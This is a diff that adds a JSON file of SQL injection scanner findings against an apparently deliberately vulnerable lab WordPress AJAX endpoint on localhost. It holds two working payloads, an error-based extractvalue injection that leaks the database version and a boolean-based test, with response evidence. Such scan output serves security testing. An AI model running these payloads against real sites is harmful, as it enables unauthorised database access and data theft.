@@ -1,0 +1,24 @@
+[
+  {
+    "vector": "generic",
+    "method": "GET",
+    "url": "http://127.0.0.1:8080/wp-admin/admin-ajax.php?action=labvuln_lookup&id=1",
+    "param": "id",
+    "technique": "error",
+    "payload": "' AND extractvalue(1,concat(0x7e,(version())))-- -",
+    "evidence": "DB error string in response",
+    "confidence": 0.95,
+    "extras": {}
+  },
+  {
+    "vector": "generic",
+    "method": "GET",
+    "url": "http://127.0.0.1:8080/wp-admin/admin-ajax.php?action=labvuln_lookup&id=1",
+    "param": "id",
+    "technique": "boolean",
+    "payload": " AND 1=1",
+    "evidence": "len(true)=167 vs len(false)=105",
+    "confidence": 0.85,
+    "extras": {}
+  }
+]
